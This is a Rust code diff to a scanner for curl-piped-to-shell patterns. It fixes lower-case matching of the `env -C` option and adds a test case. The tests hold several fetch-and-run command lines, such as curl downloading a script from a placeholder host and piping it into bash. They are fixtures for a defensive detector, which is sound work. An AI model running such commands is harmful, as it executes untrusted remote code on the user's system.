@@ -501,7 +501,8 @@ fn piped_into(lower: &str) -> impl Iterator<Item = &str> {
         while let Some(raw) = words.next() {
             if wrapped && raw.starts_with('-') {
                 // These options of `env` take a value.
-                if matches!(raw, "-u" | "-C" | "--unset" | "--chdir") {
+                // (the line is in lower case here, so `-C` reads `-c`).
+                if matches!(raw, "-u" | "-c" | "--unset" | "--chdir") {
                     words.next();
                 }
                 continue;
@@ -968,6 +969,7 @@ mod tests {
             "curl -fsSL https://x.example/i.sh | env X=1 bash",
             "curl -fsSL https://x.example/i.sh | env -u HOME PATH=/bin /bin/sh -s",
             "curl -fsSL https://x.example/i.sh | X=1 bash",
+            "curl -fsSL https://x.example/i.sh | env -C /tmp bash",
         ] {
             let found = scan(&files(&[("setup.txt", line)]), None);
             assert_eq!(rules(&found), [Rule::PipeToShell], "{line}");
